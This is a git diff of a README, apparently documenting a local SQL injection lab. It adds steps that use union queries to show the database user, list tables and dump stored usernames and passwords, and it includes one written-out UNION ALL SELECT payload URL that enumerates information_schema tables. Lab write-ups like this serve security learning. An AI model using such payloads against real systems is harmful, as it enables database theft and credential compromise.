@@ -41,7 +41,17 @@ Once the Application has been started going to the IP and port specified in the 
 <img width="1431" height="320" alt="image" src="https://github.com/user-attachments/assets/0342415d-a73d-4bef-a4ac-da0f096a384d" />
 
 3. A Union select that displays your own value for login name and password
+<img width="1060" height="476" alt="image" src="https://github.com/user-attachments/assets/4907e12f-1885-49a3-b613-5fc0abb71e98" />
 
+4. Another union that displays the mysql user and database
+<img width="1134" height="459" alt="image" src="https://github.com/user-attachments/assets/8f347360-210c-4f9b-bc38-8d40d96968b9" />
+
+5. A union that dumps all the tables in the current database
+<img width="1414" height="806" alt="image" src="https://github.com/user-attachments/assets/d55abf9c-069f-4719-b500-0a5f970b8c8e" />
+
+[Url used to get desired results](http://127.0.0.1:8090/Less-1?id=-1%E2%80%99%20UNION%20ALL%20SELECT%20%201,%E2%80%99root@localhost%E2%80%99,%20GROUP_CONCAT(Table_name%20SEPARATOR%20%E2%80%99%20%E2%80%99)FROM%20information_schema.tables%E2%80%93+)
+
+6. A union that dumps all the usernames and passwords
 
 
 
